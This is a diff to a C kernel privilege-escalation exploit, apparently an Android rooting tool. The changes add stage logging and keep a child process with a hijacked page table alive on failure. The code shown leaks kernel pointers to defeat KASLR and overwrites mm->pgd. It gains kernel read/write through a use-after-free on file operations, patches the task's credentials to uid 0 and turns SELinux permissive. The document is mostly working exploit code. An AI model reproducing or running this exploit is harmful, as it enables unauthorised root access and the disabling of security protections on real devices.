@@ -138,6 +138,17 @@ static int bind_listener = -1;
 static int lm_listener = -1;
 static int g_krw_fd = -1;
 static int g_init_cred_pinned = -1;
+
+static void stage(const char *name) {
+    info("stage %s", name);
+}
+
+static void __attribute__((noreturn)) hold_reclaim(const char *why) {
+    bad("%s; holding the reclaim in this helper; normal reboot required (do not force-stop)",
+        why);
+    for (;;)
+        sleep(3600);
+}
 static int g_stamp_offset = -1;
 static int g_stamp_hit = -1;
 static unsigned g_stamp_probes;
@@ -2593,6 +2604,7 @@ static int run_kbase_stage(void) {
     g_futex_stage = 0;
     g_live_child_pid = 0;
     reset_stage_state();
+    stage("kbase.prepare");
     if (!prepare_stack_stamp()) {
         bad("cannot prepare the stack stamp socket, errno %d", errno);
         return 0;
@@ -2603,6 +2615,7 @@ static int run_kbase_stage(void) {
     }
     gl_word page_base = g_last_page_base;
     good("controlled page 0x%llx (leaked mm 0x%llx)", GL_A(page_base), GL_A(g_last_leaked_mm));
+    stage("kbase.mm_leak");
 
     int dp[2];
     if (pipe(dp)) {
@@ -2699,6 +2712,7 @@ static int run_kbase_stage(void) {
     }
     usleep(200000);
 
+    stage("kbase.pgd_hijack");
     g_pgd_target = b_mm + 0x48; /* mm->pgd */
     make_pgd_write_payload(page_base, g_pgd_target);
     g_pgd_active = 1;
@@ -2722,25 +2736,27 @@ static int run_kbase_stage(void) {
         waited++;
     }
     if (!atomic_load(&consumer_done)) {
-        bad("pi chain walk is spinning");
-        kill_live_child(b);
-        return 0;
+        bad("pi chain walk is spinning; leaving live child B %d alive (normal reboot required)",
+            (int)b);
+        return 2;
     }
     g_pgd_active = 0;
     if (g_stamp_hit < 0) {
-        bad("pgd write did not land");
-        kill_live_child(b);
-        return 0;
+        bad("pgd write did not land; leaving live child B %d alive (normal reboot required)",
+            (int)b);
+        return 2;
     }
     good("pgd overwritten, stamp offset %d", g_stamp_offset);
+    stage("kbase.leak");
 
     size_t left = filler;
     while (left) {
         size_t want = left > sizeof(fillbuf) ? sizeof(fillbuf) : left;
         ssize_t n = read(dp[0], fillbuf, want);
         if (n <= 0) {
-            bad("pipe drain failed, errno %d", errno);
-            return 0;
+            bad("pipe drain failed, errno %d; leaving live child B %d alive (normal reboot required)",
+                errno, (int)b);
+            return 2;
         }
         left -= (size_t)n;
     }
@@ -2750,24 +2766,28 @@ static int run_kbase_stage(void) {
     pfd.revents = 0;
     int pr = poll(&pfd, 1, 3000);
     if (pr <= 0) {
-        bad("live child did not write the leak, poll %d", pr);
-        return 0;
+        bad("live child did not write the leak, poll %d; leaving live child B %d alive (normal reboot required)",
+            pr, (int)b);
+        return 2;
     }
     uint64_t val = 0;
     ssize_t got = read(dp[0], &val, 8);
     if (got != 8) {
-        bad("leak read got %zd, errno %d", got, errno);
-        return 0;
+        bad("leak read got %zd, errno %d; leaving live child B %d alive (normal reboot required)",
+            got, errno, (int)b);
+        return 2;
     }
     uint64_t anchor = 0xffffff8008b52d00ull; /* ashmem_ioctl link */
     if (val < 0xffffff8000000000ull || val >= 0xfffffffffffff000ull) {
-        bad("leaked value 0x%llx is not a kernel pointer", GL_A(val));
-        return 0;
+        bad("leaked value 0x%llx is not a kernel pointer; leaving live child B %d alive (normal reboot required)",
+            GL_A(val), (int)b);
+        return 2;
     }
     uint64_t slide = val - anchor;
     if ((slide & 0xfffull) != 0 || slide > 0x2000000000ull) {
-        bad("leaked value 0x%llx gives an invalid slide 0x%llx", GL_A(val), GL_A(slide));
-        return 0;
+        bad("leaked value 0x%llx gives an invalid slide 0x%llx; leaving live child B %d alive (normal reboot required)",
+            GL_A(val), GL_A(slide), (int)b);
+        return 2;
     }
     g_pgd_slide = slide;
     good("kaslr slide 0x%llx (ashmem_ioctl runtime 0x%llx)", GL_A(slide), GL_A(val));
@@ -2891,13 +2911,33 @@ int main(int argc, char **argv) {
                      * framework teardown does not kill it with a fake PGD. */
                     setsid();
                     int ok = run_kbase_stage();
-                    if (ok) {
+                    if (ok == 1) {
                         uint64_t msg[2] = {g_pgd_slide, (uint64_t)(uint32_t)g_live_child_pid};
                         ssize_t n = write(pfd[1], msg, sizeof(msg));
                         (void)n;
+                    } else if (ok == 2) {
+                        /* Keep the kbase child and B alive: B has the fake PGD
+                         * and must never reach exit_mmap(). The parent sees
+                         * GL_SLIDE_BAD and reports a normal-reboot recovery. */
+                        uint64_t msg[2] = {GL_SLIDE_BAD, (uint64_t)(uint32_t)g_live_child_pid};
+                        ssize_t n = write(pfd[1], msg, sizeof(msg));
+                        (void)n;
+                        close(pfd[1]);
+                        bad("kbase failed after PGD attempt; holding child %d and live child B %d alive (normal reboot required)",
+                            (int)getpid(), (int)g_live_child_pid);
+                        int dn = open("/dev/null", O_RDWR);
+                        if (dn >= 0) {
+                            dup2(dn, 0);
+                            dup2(dn, 1);
+                            dup2(dn, 2);
+                            if (dn > 2)
+                                close(dn);
+                        }
+                        for (;;)
+                            pause();
                     }
                     close(pfd[1]);
-                    if (!ok)
+                    if (ok != 1)
                         _exit(1);
                     int dn = open("/dev/null", O_RDWR);
                     if (dn >= 0) {
@@ -2924,14 +2964,25 @@ int main(int argc, char **argv) {
                 }
                 close(pfd[0]);
                 if (got_total == sizeof(msg)) {
+                    if (msg[0] == GL_SLIDE_BAD) {
+                        bad("oneshot kbase failed after PGD overwrite (live child B %llu left alive); normal reboot required (do not force-stop)",
+                            (unsigned long long)msg[1]);
+                        return 8;
+                    }
                     slide = msg[0];
                     b_child = msg[1];
                     have_result = 1;
                     break;
                 }
                 int wst = 0;
-                while (waitpid(child, &wst, 0) < 0 && errno == EINTR) {
+                pid_t wr = waitpid(child, &wst, WNOHANG);
+                if (wr == 0) {
+                    bad("oneshot kbase attempt %d failed but child %d is still alive; leaving it and live child B alive (normal reboot required)",
+                        attempt, (int)child);
+                    return 8;
                 }
+                while (wr < 0 && errno == EINTR)
+                    wr = waitpid(child, &wst, WNOHANG);
                 child = -1;
                 slide = 0;
                 b_child = 0;
@@ -3017,6 +3068,7 @@ int main(int argc, char **argv) {
         bad("cannot prepare a writable kernel page");
         return 2;
     }
+    stage("root.reclaim");
 
     /* When running in an app domain, /dev/ashmem is SELinux-denied until we
      * clear selinux_enforcing. Do that with four one-byte UAF writes (the
@@ -3059,37 +3111,34 @@ int main(int argc, char **argv) {
     if (!kernel_read_word(afd, g_fake_fops + FOPS_READ, &check) ||
         check != fops_fn(CONFIGFS_READ_FILE)) {
         bad("kernel read came back 0x%llx, errno %d", GL_A(check), errno);
-        for (;;)
-            sleep(3600);
+        hold_reclaim("kernel read failed after fops overwrite");
     }
     good("kernel read and write live");
+    stage("root.krw");
 #if GL_KERNEL64
     repair_fake_fops(afd);
 #endif
 
     if (!validate_runtime_profile(afd)) {
-        bad("profile does not match this kernel, holding the reclaim");
-        for (;;)
-            sleep(3600);
+        bad("profile does not match this kernel");
+        hold_reclaim("profile does not match this kernel");
     }
 
     if (!prepare_root_listener()) {
-        bad("no command socket, holding the reclaim");
-        for (;;)
-            sleep(3600);
+        bad("no command socket");
+        hold_reclaim("no command socket");
     }
 
     g_krw_fd = afd;
+    stage("root.cred");
     gl_word current_task = find_current_task(afd);
     if (!current_task) {
-        bad("cannot find this task in the task list, holding the reclaim");
-        for (;;)
-            sleep(3600);
+        bad("cannot find this task in the task list");
+        hold_reclaim("cannot find this task in the task list");
     }
     if (!patch_task_credentials(afd, current_task, (uint32_t)getuid(), (uint32_t)getgid())) {
         bad("credential patch failed for task 0x%llx", GL_A(current_task));
-        for (;;)
-            sleep(3600);
+        hold_reclaim("credential patch failed for current task");
     }
     set_selinux_permissive(afd);
     if (getuid() != 0 || geteuid() != 0)
@@ -3102,10 +3151,13 @@ int main(int argc, char **argv) {
     root_kbase_tree(afd);
 
     int apatch_ok = 1;
-    if (apatch)
+    if (apatch) {
+        stage("root.apatch");
         apatch_ok = setup_apatch();
+    }
 
     if (apatch) {
+        stage("root.restore");
         int restored = restore_ashmem_misc_fops(afd);
         if (restored) {
             restore_selinux_enforcing(afd);
